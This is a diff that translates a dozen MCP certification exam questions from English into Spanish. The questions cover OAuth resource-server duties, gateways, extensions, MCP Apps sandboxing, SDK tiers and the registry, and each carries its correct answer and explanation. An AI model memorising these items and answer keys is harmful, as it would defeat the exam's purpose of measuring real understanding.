-      "explanation": "Bearer tokens belong only in the Authorization header, PKCE with S256 is mandatory when supported, and Resource Indicators must be sent on both the authorization and token requests. A refresh token should never be assumed, since public clients' refresh tokens rotate and one may not be issued at all.",
+      "explanation": "Los bearer tokens pertenecen solo al encabezado Authorization, PKCE con S256 es obligatorio cuando se soporta, y los Resource Indicators deben enviarse en ambas solicitudes, la de autorización y la de token. Un refresh token nunca debería asumirse, ya que los refresh tokens de clientes públicos rotan y puede que no se emita ninguno en absoluto.",
       "references": [
         "certifications/mcpa/lessons/23-oauth-authorization"
       ]
@@ -991,19 +991,19 @@
     {
       "id": "mcpa-f-m1-049",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
-      "prompt": "A team is drawing a responsibility matrix for a new remote MCP deployment. Who is the right owner for implementing Protected Resource Metadata and validating token audience?",
+      "objective": "Mapea roles, responsabilidades, gobernanza y patrones de adopción de los equipos que construyen y despliegan MCP",
+      "prompt": "Un equipo está dibujando una matriz de responsabilidades para un nuevo despliegue MCP remoto. ¿Quién es el dueño correcto de implementar Protected Resource Metadata y validar el audience del token?",
       "type": "single",
       "options": [
-        "The server author, since these are requirements on the resource server itself",
-        "The registry publisher, since Protected Resource Metadata is part of server.json",
-        "The end user, since they are the one granting consent",
-        "The gateway operator only, and never the server author"
+        "El autor del servidor, ya que estos son requisitos sobre el servidor de recursos en sí",
+        "El publicador del registro, ya que Protected Resource Metadata es parte de server.json",
+        "El usuario final, ya que es quien otorga el consentimiento",
+        "Solo el operador de la pasarela, y nunca el autor del servidor"
       ],
       "correct": [
         0
       ],
-      "explanation": "Protected Resource Metadata and audience validation are requirements on the MCP server acting as an OAuth resource server, so the server author owns implementing them, distinct from the end user's consent role, the registry publisher's metadata role, or a gateway operator who may add further enforcement but does not replace this duty.",
+      "explanation": "Protected Resource Metadata y la validación de audience son requisitos sobre el servidor MCP que actúa como servidor de recursos OAuth, así que el autor del servidor es dueño de implementarlos, distinto del rol de consentimiento del usuario final, el rol de metadatos del publicador del registro o un operador de pasarela que puede agregar más imposición pero no reemplaza este deber.",
       "references": [
         "certifications/mcpa/lessons/28-roles-and-adoption"
       ]
@@ -1011,19 +1011,19 @@
     {
       "id": "mcpa-f-m1-050",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
-      "prompt": "A team exposes a prompt that takes a repository argument, and users keep mistyping repository names in the host's form. Which MCP capability lets the host suggest valid values while the user types?",
+      "objective": "Selecciona casos de uso operativos y las primitivas o extensiones que encajan en cada uno",
+      "prompt": "Un equipo expone un prompt que toma un argumento de repositorio, y los usuarios siguen escribiendo mal nombres de repositorio en el formulario del host. ¿Qué capacidad MCP permite al host sugerir valores válidos mientras el usuario escribe?",
       "type": "single",
       "options": [
-        "A subscriptions/listen stream that pushes every repository name to the client in advance",
-        "The completion/complete request, which returns suggested values for a prompt argument",
-        "An elicitation/create request that the host sends to the server for every character typed",
-        "A resources/list call on every keystroke, filtered by the host down to repository names"
+        "Un stream subscriptions/listen que empuja al cliente todos los nombres de repositorio por adelantado",
+        "La solicitud completion/complete, que devuelve valores sugeridos para un argumento de prompt",
+        "Una solicitud elicitation/create que el host envía al servidor por cada carácter tipeado",
+        "Una llamada resources/list en cada pulsación de tecla, filtrada por el host hasta nombres de repositorio"
       ],
       "correct": [
         1
       ],
-      "explanation": "Argument completion is the utility built for this: the host calls completion/complete with a reference to the prompt and the partial argument value, and the server returns up to 100 suggested values. Listing resources or streaming notifications is not a completion mechanism, and elicitation is a server request for user input, not a host lookup against the server.",
+      "explanation": "La completion de argumentos es la utilidad construida para esto: el host llama completion/complete con una referencia al prompt y el valor parcial del argumento, y el servidor devuelve hasta 100 valores sugeridos. Listar recursos o transmitir notificaciones no es un mecanismo de completion, y elicitation es una solicitud del servidor de entrada del usuario, no una búsqueda del host contra el servidor.",
       "references": [
         "certifications/mcpa/lessons/13-prompts-and-completion",
         "certifications/mcpa/lessons/29-operational-use-cases"
@@ -1032,19 +1032,19 @@
     {
       "id": "mcpa-f-m1-051",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
-      "prompt": "A third-party extension published as com.example/my-extension makes a breaking change to its wire format. The maintainer wants integrations built against the old behavior to keep working unmodified. What should the maintainer do?",
+      "objective": "Razona sobre portabilidad del ecosistema entre clientes, servidores, SDKs, extensiones, gateways y registros",
+      "prompt": "Una extensión de terceros publicada como com.example/my-extension hace un cambio incompatible con su formato de mensaje. El mantenedor quiere que las integraciones construidas contra el comportamiento viejo sigan funcionando sin modificación. ¿Qué debería hacer el mantenedor?",
       "type": "single",
       "options": [
-        "Keep the same identifier, since extension identifiers are versioned automatically behind the scenes",
-        "Remove the old identifier entirely so no client can accidentally negotiate the outdated behavior",
-        "Publish the breaking change under a new identifier, such as com.example/my-extension-v2, rather than reusing the old one",
-        "Keep the same identifier, since every client is required to renegotiate extensions on each request anyway"
+        "Mantener el mismo identificador, ya que los identificadores de extensión se versionan automáticamente tras bambalinas",
+        "Eliminar por completo el identificador viejo para que ningún cliente pueda negociar accidentalmente el comportamiento desactualizado",
+        "Publicar el cambio incompatible bajo un nuevo identificador, como com.example/my-extension-v2, en lugar de reutilizar el viejo",
+        "Mantener el mismo identificador, ya que todo cliente está obligado a renegociar extensiones en cada solicitud de todas formas"
       ],
       "correct": [
         2
       ],
-      "explanation": "A breaking change to an extension needs a new identifier so old and new behavior can be negotiated and run side by side, since identifiers are not automatically versioned and removing the old one outright would break every integration still relying on it instead of only the ones that opt in.",
+      "explanation": "Un cambio incompatible a una extensión necesita un nuevo identificador para que el comportamiento viejo y nuevo puedan negociarse y ejecutarse lado a lado, ya que los identificadores no se versionan automáticamente y eliminar el viejo de plano rompería toda integración que aún dependa de él en lugar de solo las que optan por él.",
       "references": [
         "certifications/mcpa/lessons/30-the-extensions-framework"
       ]
@@ -1052,19 +1052,19 @@
     {
       "id": "mcpa-f-m1-052",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
-      "prompt": "An MCP Apps interface asks for camera access by including camera in its permissions metadata, and the app's developer assumes the camera will now be available inside the sandboxed iframe. Is that assumption correct?",
+      "objective": "Selecciona casos de uso operativos y las primitivas o extensiones que encajan en cada uno",
+      "prompt": "Una interfaz MCP Apps pide acceso a la cámara incluyendo camera en sus metadatos de permissions, y el desarrollador de la app asume que la cámara estará ahora disponible dentro del iframe con sandbox. ¿Es correcta esa suposición?",
       "type": "single",
       "options": [
-        "No, because permissions metadata only ever applies to network access, never device hardware",
-        "Yes, but only for microphone and geolocation, never specifically for camera",
-        "Yes, since declaring a permission in that metadata field is what grants it immediately",
-        "No, since the host may honor a requested permission but the app should never assume it was actually granted"
+        "No, porque los metadatos de permissions solo se aplican al acceso de red, nunca al hardware del dispositivo",
+        "Sí, pero solo para micrófono y geolocalización, nunca específicamente para la cámara",
+        "Sí, ya que declarar un permission en ese campo de metadatos es lo que lo otorga de inmediato",
+        "No, ya que el host puede honrar un permission solicitado pero la app nunca debería asumir que fue realmente otorgado"
       ],
       "correct": [
         3
       ],
-      "explanation": "Permissions such as camera, microphone, geolocation, and clipboardWrite are requests the host may choose to honor, not guarantees, so a well-behaved app treats a declared permission as optional and checks at runtime rather than assuming the capability is present just because it was requested.",
+      "explanation": "Los permissions como camera, microphone, geolocation y clipboardWrite son solicitudes que el host puede elegir honrar, no garantías, así que una app bien comportada trata un permission declarado como opcional y verifica en tiempo de ejecución en lugar de asumir que la capacidad está presente solo porque fue solicitada.",
       "references": [
         "certifications/mcpa/lessons/31-mcp-apps"
       ]
@@ -1072,19 +1072,19 @@
     {
       "id": "mcpa-f-m1-053",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
-      "prompt": "A platform team is putting a gateway in front of several internal MCP servers so client requests can be routed without the gateway parsing every request body. What should the gateway route on?",
+      "objective": "Razona sobre portabilidad del ecosistema entre clientes, servidores, SDKs, extensiones, gateways y registros",
+      "prompt": "Un equipo de plataforma está colocando una pasarela frente a varios servidores MCP internos para que las solicitudes de clientes puedan enrutarse sin que la pasarela analice cada cuerpo de solicitud. ¿Sobre qué debería enrutar la pasarela?",
       "type": "single",
       "options": [
-        "The Mcp-Method and Mcp-Name headers, validating them against the body rather than trusting them blindly",
-        "The clientInfo field inside the request metadata, since it uniquely identifies which server should handle the request",
-        "The JSON-RPC id, since ids encode which server originally issued them",
-        "The cacheScope field, since it was designed to carry routing information"
+        "Los encabezados Mcp-Method y Mcp-Name, validándolos contra el cuerpo en lugar de confiarlos a ciegas",
+        "El campo clientInfo dentro de los metadatos de la solicitud, ya que identifica de forma única qué servidor debería manejar la solicitud",
+        "El id JSON-RPC, ya que los ids codifican qué servidor los emitió originalmente",
+        "El campo cacheScope, ya que fue diseñado para llevar información de enrutamiento"
       ],
       "correct": [
         0
       ],
-      "explanation": "The required headers exist precisely so a gateway can route and enforce policy without parsing every body, but it must still validate that the headers agree with the body and reject a mismatch, rather than routing on clientInfo, which is self-reported, or on fields never meant for routing.",
+      "explanation": "Los encabezados requeridos existen precisamente para que una pasarela pueda enrutar e imponer políticas sin analizar cada cuerpo, pero aún debe validar que los encabezados concuerden con el cuerpo y rechazar una discrepancia, en lugar de enrutar por clientInfo, que es autorreportado, o por campos nunca destinados al enrutamiento.",
       "references": [
         "certifications/mcpa/lessons/32-registry-gateways-and-sdk-tiers",
         "certifications/mcpa/lessons/19-transports-and-http-headers"
@@ -1093,19 +1093,19 @@
     {
       "id": "mcpa-f-m1-054",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
-      "prompt": "A team preparing for a production launch wants one end-to-end rehearsal that exercises discovery, a validated tool call, a consent round trip, and audit logging together, rather than testing each in isolation. What kind of exercise does this describe?",
+      "objective": "Mapea roles, responsabilidades, gobernanza y patrones de adopción de los equipos que construyen y despliegan MCP",
+      "prompt": "Un equipo que se prepara para un lanzamiento a producción quiere un solo ensayo de extremo a extremo que ejercite juntos el descubrimiento, una llamada de herramienta validada, un viaje de ida y vuelta de consentimiento MRTR y registro de auditoría, en lugar de probar cada uno de forma aislada. ¿Qué tipo de ejercicio describe esto?",
       "type": "single",
       "options": [
-        "A registry namespace verification check performed once before any server is first published",
-        "An integrated readiness rehearsal spanning discovery, execution, consent, and audit together",
-        "A load test that only measures raw requests successfully processed per second overall",
-        "A narrow unit test that only exercises a single JSON Schema validator function"
+        "Una verificación de namespace del registro realizada una vez antes de publicar cualquier servidor por primera vez",
+        "Un ensayo integrado de preparación que abarca junto descubrimiento, ejecución, consentimiento y auditoría",
+        "Una prueba de carga que solo mide solicitudes crudas procesadas con éxito por segundo en total",
+        "Una prueba unitaria estrecha que solo ejerce una sola función validadora de JSON Schema"
       ],
       "correct": [
         1
       ],
-      "explanation": "Rehearsing one full exchange that touches discovery, validated tool execution, MRTR consent, and audit logging together is an integrated readiness check spanning every domain, which is a different exercise from a narrow unit test, a pure throughput load test, or a registry ownership check.",
+      "explanation": "Ensayar un intercambio completo que toca junto descubrimiento, ejecución de herramienta validada, consentimiento MRTR y registro de auditoría es una verificación integrada de preparación que abarca todos los dominios, lo cual es un ejercicio distinto a una prueba unitaria estrecha, una prueba de carga de rendimiento puro o una verificación de propiedad del registro.",
       "references": [
         "certifications/mcpa/lessons/33-mcpa-capstone-readiness"
       ]
@@ -1113,19 +1113,19 @@
     {
       "id": "mcpa-f-m1-055",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
-      "prompt": "A team is connecting a nightly batch job, with no human present, to an MCP server for a machine-to-machine integration. Ordinary user-facing OAuth consent screens do not fit this case. What should the team reach for?",
+      "objective": "Selecciona casos de uso operativos y las primitivas o extensiones que encajan en cada uno",
+      "prompt": "Un equipo está conectando un trabajo por lotes nocturno, sin presencia humana, a un servidor MCP para una integración máquina-a-máquina. Las pantallas ordinarias de consentimiento OAuth hacia usuarios no encajan en este caso. ¿A qué debería recurrir el equipo?",
       "type": "single",
       "options": [
-        "URL-mode elicitation, since it is specifically designed for out-of-band human approval",
-        "A server-minted handle, since such handles fully replace authorization for automated batch clients",
-        "The OAuth Client Credentials extension, built for machine-to-machine clients such as CI or daemons",
-        "Dynamic Client Registration, since it removes the need for any authorization at all"
+        "Elicitation en modo URL, ya que está diseñada específicamente para aprobación humana fuera de banda",
+        "Un handle emitido por el servidor, ya que tales handles reemplazan completamente la autorización para clientes de batch automatizados",
+        "La extensión OAuth Client Credentials, construida para clientes máquina-a-máquina como CI o daemons",
+        "Dynamic Client Registration, ya que elimina la necesidad de cualquier autorización en absoluto"
       ],
       "correct": [
         2
       ],
-      "explanation": "The OAuth Client Credentials extension is built for machine-to-machine clients like CI jobs and daemons that have no human present to complete an interactive consent flow, unlike elicitation which needs a human, DCR which only registers a client rather than removing authorization, or handles which address state, not identity.",
+      "explanation": "La extensión OAuth Client Credentials está construida para clientes máquina-a-máquina como trabajos de CI y daemons que no tienen presencia humana para completar un flujo de consentimiento interactivo, a diferencia de elicitation que necesita un humano, DCR que solo registra un cliente en lugar de eliminar la autorización, o handles que abordan estado, no identidad.",
       "references": [
         "certifications/mcpa/lessons/29-operational-use-cases"
       ]
@@ -1133,19 +1133,19 @@
     {
       "id": "mcpa-f-m1-056",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
-      "prompt": "A platform team is choosing an SDK to build a new production MCP server and wants strong guarantees about spec conformance and how fast critical bugs get fixed. Which SDK tier should they prefer, all else equal?",
+      "objective": "Mapea roles, responsabilidades, gobernanza y patrones de adopción de los equipos que construyen y despliegan MCP",
+      "prompt": "Un equipo de plataforma está eligiendo un SDK para construir un nuevo servidor MCP de producción y quiere garantías fuertes sobre conformidad con la especificación y la velocidad de corrección de errores críticos. ¿Qué tier de SDK deberían preferir, a igualdad del resto?",
       "type": "single",
       "options": [
-        "Tier 3, since experimental SDKs get the newest features first",
-        "Whichever tier has the largest download count, since popularity is the only signal that matters",
-        "Tier 2, since an 80 percent conformance pass rate is the ecosystem norm",
-        "Tier 1, since it passes full conformance tests and commits to fast triage and bug fixes"
+        "Tier 3, ya que los SDKs experimentales reciben las funciones más nuevas primero",
+        "El nivel que tenga el mayor conteo de descargas, ya que la popularidad es la única señal que importa",
+        "Tier 2, ya que una tasa de aprobación de conformidad del 80 por ciento es la norma del ecosistema",
+        "Tier 1, ya que pasa las pruebas de conformidad completas y se compromete a triage y corrección de errores rápidos"
       ],
       "correct": [
         3
       ],
-      "explanation": "SDK tiering gives Tier 1 the strongest guarantees, full conformance test passage plus fast triage and critical bug fix commitments, which matters directly for a production deployment, while Tier 2 accepts a lower conformance bar and Tier 3 is explicitly experimental regardless of its download popularity.",
+      "explanation": "La clasificación por niveles de SDKs le da a Tier 1 las garantías más fuertes, paso de la suite de conformidad completa más compromisos de triage rápido y corrección de errores críticos, lo cual importa directamente para un despliegue de producción, mientras que Tier 2 acepta una barra de conformidad más baja y Tier 3 es explícitamente experimental independientemente de su popularidad de descargas.",
       "references": [
         "certifications/mcpa/lessons/28-roles-and-adoption"
       ]
@@ -1153,19 +1153,19 @@
     {
       "id": "mcpa-f-m1-057",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
-      "prompt": "A working group wants to incubate a new MCP extension in the open before proposing it as an official one. Where does that early work belong under the extensions process?",
+      "objective": "Razona sobre portabilidad del ecosistema entre clientes, servidores, SDKs, extensiones, gateways y registros",
+      "prompt": "Un grupo de trabajo quiere incubar una nueva extensión MCP en abierto antes de proponerla como oficial. ¿Dónde pertenece ese trabajo temprano bajo el proceso de extensiones?",
       "type": "single",
       "options": [
-        "In an experimental-ext- repository owned by a Working Group or Interest Group",
-        "Directly inside the core specification's draft, since every extension starts as a core feature",
-        "In any private fork, since extensions need no public process before clients adopt them",
-        "Under the io.modelcontextprotocol prefix right away, since official status comes with publication"
+        "En un repositorio experimental-ext- propiedad de un Working Group o Interest Group",
+        "Directamente dentro del borrador de la especificación core, ya que toda extensión comienza como función core",
+        "En cualquier fork privado, ya que las extensiones no necesitan un proceso público antes de que los clientes las adopten",
+        "Bajo el prefijo io.modelcontextprotocol de inmediato, ya que el estado oficial viene con la publicación"
       ],
       "correct": [
         0
       ],
-      "explanation": "Experimental extensions live in repositories with the experimental-ext- prefix that belong to a Working Group or Interest Group; becoming official goes through an Extensions Track SEP with a reference implementation in an official SDK and review by the Core Maintainers. The io.modelcontextprotocol prefix is not claimed by publishing, and extensions stay out of the core specification.",
+      "explanation": "Las extensiones experimentales viven en repositorios con el prefijo experimental-ext- que pertenecen a un Working Group o Interest Group; volverse oficial pasa por un SEP de Extensions Track con una implementación de referencia en un SDK oficial y revisión de los Core Maintainers. El prefijo io.modelcontextprotocol no se reclama por publicar, y las extensiones quedan fuera de la especificación core.",
       "references": [
         "certifications/mcpa/lessons/30-the-extensions-framework"
       ]
@@ -1173,19 +1173,19 @@
     {
       "id": "mcpa-f-m1-058",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
-      "prompt": "An aggregator team plans to mirror the official MCP Registry into its own catalog for customers. What does the registry's current status tell the team to plan for?",
+      "objective": "Razona sobre portabilidad del ecosistema entre clientes, servidores, SDKs, extensiones, gateways y registros",
+      "prompt": "Un equipo agregador planea reflejar el Registro MCP oficial en su propio catálogo para clientes. ¿Qué le dice el estado actual del registro al equipo para planificar?",
       "type": "single",
       "options": [
-        "A mandatory security scan of every package, since the registry certifies server code",
-        "Breaking changes or data resets before general availability, since the registry is in preview",
-        "Paid access tiers, since mirroring the registry requires a commercial license agreement",
-        "Nothing special, since the registry is generally available with a frozen data model"
+        "Un escaneo de seguridad obligatorio de cada paquete, ya que el registro certifica el código de servidor",
+        "Cambios incompatibles o reinicios de datos antes de la disponibilidad general, ya que el registro está en vista previa",
+        "Tiers de acceso pagados, ya que reflejar el registro requiere un acuerdo de licencia comercial",
+        "Nada especial, ya que el registro está disponible generalmente con un modelo de datos congelado"
       ],
       "correct": [
         1
       ],
-      "explanation": "The MCP Registry is in preview, and its maintainers warn that breaking changes or data resets may happen before general availability, so an aggregator should design for re-syncs and schema changes. The registry hosts metadata and delegates security scanning to package registries and downstream aggregators; it does not certify server code.",
+      "explanation": "El Registro MCP está en vista previa, y sus mantenedores advierten que pueden ocurrir cambios incompatibles o reinicios de datos antes de la disponibilidad general, así que un agregador debería diseñar para resincronizaciones y cambios de esquema. El registro aloja metadatos y delega el escaneo de seguridad a registros de paquetes y agregadores descendentes; no certifica el código de servidor.",
       "references": [
         "certifications/mcpa/lessons/32-registry-gateways-and-sdk-tiers"
       ]
@@ -1193,21 +1193,21 @@
     {
       "id": "mcpa-f-m1-059",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
-      "prompt": "A host developer is implementing support for the MCP Apps extension and reading how the UI resource's own metadata constrains the sandboxed iframe. Which three statements are correct? Select three.",
+      "objective": "Selecciona casos de uso operativos y las primitivas o extensiones que encajan en cada uno",
+      "prompt": "Un desarrollador de host está implementando soporte para la extensión MCP Apps y leyendo cómo los metadatos propios del recurso UI restringen el iframe con sandbox. ¿Cuáles tres afirmaciones son correctas? Selecciona tres.",
       "type": "multiple",
       "options": [
-        "The UI resource is fetched through an ordinary resources/read call and carries the mime type text/html;profile=mcp-app",
-        "When the UI resource's metadata omits csp entirely, the host must apply a restrictive default that blocks outgoing connections",
-        "Requesting camera or microphone access through the permissions metadata grants it automatically without any host involvement",
-        "The UI resource's csp metadata is an object of domain lists, such as connectDomains and frameDomains, not one flat list of allowed origins"
+        "El recurso UI se obtiene a través de una llamada resources/read ordinaria y lleva el tipo mime text/html;profile=mcp-app",
+        "Cuando los metadatos del recurso UI omiten csp por completo, el host debe aplicar un valor por defecto restrictivo que bloquee conexiones salientes",
+        "Solicitar acceso a cámara o micrófono a través de los metadatos de permissions lo otorga automáticamente sin participación alguna del host",
+        "Los metadatos csp del recurso UI son un objeto de listas de dominios, como connectDomains y frameDomains, no una sola lista plana de orígenes permitidos"
       ],
       "correct": [
         0,
         1,
         3
       ],
-      "explanation": "The csp metadata on the UI resource is structured as domain-list fields such as connectDomains, resourceDomains, frameDomains, and baseUriDomains rather than a flat origin list, an omitted csp forces a restrictive default that blocks outgoing connections, and the resource itself is retrieved with a normal resources/read call carrying the mcp-app HTML profile. Permissions such as camera and microphone are never granted automatically just because an app asks for them.",
+      "explanation": "Los metadatos csp sobre el recurso UI están estructurados como campos de lista de dominios como connectDomains, resourceDomains, frameDomains y baseUriDomains en lugar de una lista plana de orígenes, un csp omitido fuerza un valor por defecto restrictivo que bloquee conexiones salientes, y el recurso en sí se recupera con una llamada resources/read normal que lleva el perfil HTML mcp-app. Los permissions como camera y microphone nunca se otorgan automáticamente solo porque una app los pida.",
       "references": [
         "certifications/mcpa/lessons/31-mcp-apps"
       ]
@@ -1215,21 +1215,21 @@
     {
       "id": "mcpa-f-m1-060",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
-      "prompt": "A capstone readiness review is checking whether a team's end-to-end rehearsal actually covers the full 2026-07-28 surface before certification. Which three elements should the rehearsal include? Select three.",
+      "objective": "Mapea roles, responsabilidades, gobernanza y patrones de adopción de los equipos que construyen y despliegan MCP",
+      "prompt": "Una revisión de preparación de capstone está verificando si el ensayo de extremo a extremo de un equipo realmente cubre toda la superficie 2026-07-28 antes de la certificación. ¿Cuáles tres elementos debería incluir el ensayo? Selecciona tres.",
       "type": "multiple",
       "options": [
-        "Audience validation of the token presented for the server, rejecting one issued for another resource",
-        "A legacy initialize handshake, kept in the main request path so both eras share one code path",
-        "Trace context propagated end to end so the exchange can be attributed and reviewed afterward",
-        "An MRTR consent round trip using a new request id and an integrity-protected requestState"
+        "Validación de audience del token presentado para el servidor, rechazando uno emitido para otro recurso",
+        "Un saludo initialize heredado, mantenido en el camino principal de solicitudes para que ambas eras compartan un camino de código",
+        "Contexto de traza propagado de extremo a extremo para que el intercambio pueda atribuirse y revisarse después",
+        "Un viaje de ida y vuelta de consentimiento MRTR usando un nuevo id de solicitud y un requestState protegido por integridad"
       ],
       "correct": [
         0,
         2,
         3
       ],
-      "explanation": "A thorough readiness rehearsal exercises a proper MRTR consent round trip, strict audience validation against token misuse, and end-to-end trace propagation for auditability. A legacy initialize handshake does not belong in the 2026-07-28 main path, since that request was removed rather than kept as a shared code path.",
+      "explanation": "Un ensayo de preparación exhaustivo ejerce un viaje de ida y vuelta de consentimiento MRTR correcto, validación estricta de audience contra mal uso de tokens y propagación de traza de extremo a extremo para auditabilidad. Un saludo initialize heredado no pertenece al camino principal 2026-07-28, ya que esa solicitud fue eliminada en lugar de mantarse como camino de código compartido.",
       "references": [
         "certifications/mcpa/lessons/33-mcpa-capstone-readiness"
       ]
